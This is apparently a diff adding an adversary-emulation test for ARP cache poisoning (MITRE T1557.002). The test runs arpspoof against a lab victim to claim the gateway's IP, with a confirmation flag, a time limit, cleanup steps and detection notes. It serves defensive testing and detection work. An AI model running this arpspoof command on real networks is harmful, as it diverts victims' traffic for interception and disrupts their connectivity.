@@ -1,0 +1,83 @@
+attack_technique: T1557.002
+display_name: 'Adversary-in-the-Middle: ARP Cache Poisoning'
+tactics:
+  - credential-access
+  - collection
+description: Adversaries send forged ARP replies so other hosts map an IP address (often the gateway's) to the adversary's
+  MAC address, putting themselves in the middle of the victims' traffic.
+defenses:
+  - Dynamic ARP Inspection and port security on switches; static ARP entries for critical hosts.
+  - Network monitoring for ARP anomalies.
+tests:
+  - id: 3f5475a9-810b-5336-b03d-d0d736594303
+    name: One lab host's ARP cache poisoned with arpspoof for a short time
+    description: Sends forged ARP replies with arpspoof (dsniff) to one lab victim, claiming the gateway's IP address
+      belongs to this host, for a short time; then arpspoof re-sends the correct mapping. While it runs, the victim's
+      traffic to that IP comes here (and is dropped, so the victim briefly loses connectivity). Use an isolated lab
+      network only; needs confirm_lan_poisoning=yes.
+    source:
+      type: original
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      interface:
+        description: Network interface on the isolated lab network.
+        type: string
+        default: eth0
+      victim_ip:
+        description: Lab victim whose ARP cache is poisoned. Required.
+        type: string
+        default: ''
+      spoofed_ip:
+        description: IP address to claim (usually the lab gateway). Required.
+        type: string
+        default: ''
+      seconds:
+        description: How long arpspoof runs.
+        type: integer
+        default: 15
+      confirm_lan_poisoning:
+        description: Type yes to poison the lab victim's ARP cache.
+        type: string
+        default: 'no'
+    dependencies:
+      - check: command -v arpspoof >/dev/null 2>&1 && command -v timeout >/dev/null 2>&1 && [ -n "#{victim_ip}" ]
+          && [ -n "#{spoofed_ip}" ] && [ -n "#{interface}" ]
+        shell: sh
+        description: arpspoof (dsniff) is installed and interface, victim_ip and spoofed_ip are set
+    execute:
+      shell: sh
+      command: |
+        [ "#{confirm_lan_poisoning}" = yes ] || { echo "set confirm_lan_poisoning=yes to poison the lab victim's ARP cache"; exit 1; }
+        d=/tmp/simtest-T1557.002
+        rm -rf "$d"; mkdir -p "$d" || exit 1
+        timeout -s INT #{seconds} arpspoof -i "#{interface}" -t "#{victim_ip}" "#{spoofed_ip}" > "$d/arpspoof.log" 2>&1
+        sent=$(grep -c "is-at" "$d/arpspoof.log")
+        head -n 3 "$d/arpspoof.log"; tail -n 3 "$d/arpspoof.log"
+        echo "forged ARP replies sent to #{victim_ip}: $sent (arpspoof re-ARPs the real mapping when it stops)"
+        [ "$sent" -ge 3 ] || exit 1
+    success_criteria: arpspoof sends at least three forged replies to the victim and stops after the set time.
+    cleanup:
+      shell: sh
+      command: |
+        pkill -INT -f "arpspoof -i #{interface} -t #{victim_ip}" 2>/dev/null
+        rm -rf /tmp/simtest-T1557.002
+      verify: '! pgrep -f "arpspoof -i #{interface} -t #{victim_ip}" > /dev/null && [ ! -e /tmp/simtest-T1557.002
+        ]'
+    analyst_notes:
+      triage: Gratuitous or unsolicited ARP replies, one MAC address claiming several IPs (especially the gateway's),
+        Dynamic ARP Inspection and IDS alerts (arpwatch 'flip flop'), and tools such as arpspoof, bettercap, ettercap
+        or Responder running on hosts.
+      false_positives: Some HA failovers and VRRP send gratuitous ARP; a workstation claiming the gateway's IP is
+        the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1557/002/
+      - https://www.monkey.org/~dugsong/dsniff/
